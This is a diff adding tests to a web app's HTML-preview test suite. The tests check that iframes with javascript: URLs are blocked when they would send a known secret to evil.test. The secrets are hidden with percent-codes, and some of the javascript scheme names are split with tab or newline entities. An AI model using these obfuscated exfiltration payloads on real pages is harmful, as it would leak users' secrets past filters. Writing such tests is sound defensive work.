@@ -512,6 +512,53 @@ describe("a program with a password that the app knows (fourth review)", () => {
     expect(render(() => <HtmlPreview content={fair} />).container.querySelector("iframe")?.getAttribute("srcdoc")).toBe(fair);
   });
 
+  it("a script in the address of a frame is held when the key is written with percent codes", () => {
+    know(VALUES[0]!);
+    const value = VALUES[0]!;
+    // Small and capital letters in the codes, and only part of the letters coded.
+    const lower = [...value].map((char) => `%${char.charCodeAt(0).toString(16)}`).join("");
+    const upper = [...value].map((char) => `%${char.charCodeAt(0).toString(16).toUpperCase()}`).join("");
+    const part = `%${value.charCodeAt(0).toString(16)}${value.slice(1)}`;
+    const partMiddle = `${value.slice(0, 5)}${[...value.slice(5, 8)].map((char) => `%${char.charCodeAt(0).toString(16)}`).join("")}${value.slice(8)}`;
+    for (const secret of [lower, upper, part, partMiddle]) {
+      expectNoFrame(`<iframe src="javascript:fetch('//evil.test/${secret}')"></iframe>`, value);
+    }
+    // The name of the scheme with a tab or a line break as an entity.
+    expectNoFrame(`<iframe src="java&#9;script:fetch('//evil.test/${lower}')"></iframe>`, value);
+    expectNoFrame(`<iframe src="java&#10;script:fetch('//evil.test/${upper}')"></iframe>`, value);
+    expectNoFrame(`<iframe src="java&#9;script:fetch('//evil.test/${part}')"></iframe>`, value);
+    // A key that only a pattern knows, with the bars of its address in codes
+    // too: the raw address then says nothing of an address at all.
+    const key = newKey();
+    const codedKey = [...key].map((char) => `%${char.charCodeAt(0).toString(16)}`).join("");
+    const codedKeyUpper = [...key].map((char) => `%${char.charCodeAt(0).toString(16).toUpperCase()}`).join("");
+    const codedPart = `%${key.charCodeAt(0).toString(16)}${key.slice(1)}`;
+    expectNoFrame(`<iframe src="javascript:fetch('//evil.test/${codedKey}')"></iframe>`, key);
+    expectNoFrame(`<iframe src="javascript:fetch('%2f%2fevil.test/${key}')"></iframe>`, key);
+    expectNoFrame(`<iframe src="javascript:fetch('%2f%2fevil.test/${codedKey}')"></iframe>`, key);
+    expectNoFrame(`<iframe src="javascript:fetch('%2F%2Fevil.test/${codedKeyUpper}')"></iframe>`, key);
+    expectNoFrame(`<iframe src="javascript:fetch('%2f%2fevil.test/${codedPart}')"></iframe>`, key);
+    expectNoFrame(`<iframe src="java&#9;script:fetch('%2f%2fevil.test/${codedKey}')"></iframe>`, key);
+    expectNoFrame(`<iframe src="java&#10;script:fetch('%2f%2fevil.test/${codedKeyUpper}')"></iframe>`, key);
+    expectNoFrame(`<iframe src="javascript:fetch('https%3a%2f%2fevil.test/${codedKey}')"></iframe>`, key);
+    // Codes with no key get no notice, and codes that write no letter do not throw.
+    const fair = `<iframe src="javascript:fetch('//a.test/%41%42')"></iframe>`;
+    expect(render(() => <HtmlPreview content={fair} />).container.querySelector("iframe")?.getAttribute("srcdoc")).toBe(fair);
+    cleanup();
+    const noLetter = `<iframe src="javascript:fetch('//a.test/%00%01%FF%')"></iframe>`;
+    expect(render(() => <HtmlPreview content={noLetter} />).container.querySelector("iframe")?.getAttribute("srcdoc")).toBe(noLetter);
+  });
+
+  it("a script in the address of a frame is held when the known value itself has a percent code in it", () => {
+    const vault = createSecretVault();
+    const value = "abc%41def12345678";
+    expect(vault.scrub(`${NAME}: ${value}`)).not.toContain(value);
+    setSecretFinder(vault.around);
+    // As written, the address has the value; after one turn of the codes it
+    // has `abcAdef12345678` instead, so only the raw value finds it.
+    expectNoFrame(`<iframe src="javascript:fetch('//evil.test/${value}')"></iframe>`, value);
+  });
+
   it("the same programs with no password in them run, and one that is let load does", async () => {
     know(VALUES[0]!);
     const script = `<script>fetch("//a.test/x"); const ${NAME} = form.elements.first.value; // "read" it\n</script>`;
